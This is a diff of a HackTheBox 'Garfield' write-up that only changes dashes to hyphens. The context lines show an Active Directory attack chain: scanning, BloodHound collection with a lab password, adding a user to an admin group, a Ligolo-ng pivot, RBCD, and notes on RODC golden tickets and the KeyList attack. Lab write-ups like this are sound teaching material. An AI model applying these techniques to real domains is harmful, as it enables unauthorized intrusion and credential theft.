@@ -1,8 +1,8 @@
-# Garfield — HackTheBox
+# Garfield - HackTheBox
 
 | Field | Detail |
 |---|---|
-| Target | DC01.garfield.htb — 10.129.16.120 |
+| Target | DC01.garfield.htb - 10.129.16.120 |
 | Domain | garfield.htb |
 | OS | Windows Server 2019 |
 | Difficulty | Hard |
@@ -40,9 +40,9 @@ echo '192.168.100.2 RODC01.garfield.htb RODC01' | sudo tee -a /etc/hosts
 nmap -sC -sV -p- --min-rate 5000 10.129.16.120
 ```
 
-Port 2179 (Hyper-V vmrdp) signals the presence of internal VMs — this is where RODC01 lives.
+Port 2179 (Hyper-V vmrdp) signals the presence of internal VMs - this is where RODC01 lives.
 
-## BloodHound — ACL Abuse & scriptPath Injection
+## BloodHound - ACL Abuse & scriptPath Injection
 
 ```bash
 bloodhound-python -u j.arbuckle -p 'Th1sD4mnC4t!@1978' \
@@ -74,7 +74,7 @@ type C:\Users\l.wilson\Desktop\user.txt
 Add-ADGroupMember -Identity 'RODC Administrators' -Members l.wilson_adm
 ```
 
-## Pivot — Ligolo-ng
+## Pivot - Ligolo-ng
 
 ```bash
 # Kali
@@ -89,7 +89,7 @@ session
 tunnel_start --tun ligolo
 ```
 
-## RBCD — SYSTEM on RODC01
+## RBCD - SYSTEM on RODC01
 
 ```bash
 # Create fake computer
@@ -174,10 +174,10 @@ type C:\Users\Administrator\Desktop\root.txt
 
 ## Key Concepts
 
-**RODC and krbtgt_XXXX** — Each RODC has its own krbtgt account with an independent AES256 key. The `rodcNumber` in the ticket's kvno field identifies which key signed the TGT. DC01 routes KeyList requests accordingly.
+**RODC and krbtgt_XXXX** - Each RODC has its own krbtgt account with an independent AES256 key. The `rodcNumber` in the ticket's kvno field identifies which key signed the TGT. DC01 routes KeyList requests accordingly.
 
-**KeyList Attack** — KERB-KEY-LIST-REQ allows a legitimate RODC to request credentials of users in its replication allowlist. By forging a RODC Golden Ticket, the same mechanism is exploited offensively.
+**KeyList Attack** - KERB-KEY-LIST-REQ allows a legitimate RODC to request credentials of users in its replication allowlist. By forging a RODC Golden Ticket, the same mechanism is exploited offensively.
 
-**RBCD** — Resource-Based Constrained Delegation only requires GenericWrite on the target computer object — no Domain Admin needed.
+**RBCD** - Resource-Based Constrained Delegation only requires GenericWrite on the target computer object - no Domain Admin needed.
 
-**Ligolo-ng vs Chisel** — Ligolo-ng creates a TUN interface routing all traffic transparently. No per-tool proxy configuration required.
+**Ligolo-ng vs Chisel** - Ligolo-ng creates a TUN interface routing all traffic transparently. No per-tool proxy configuration required.
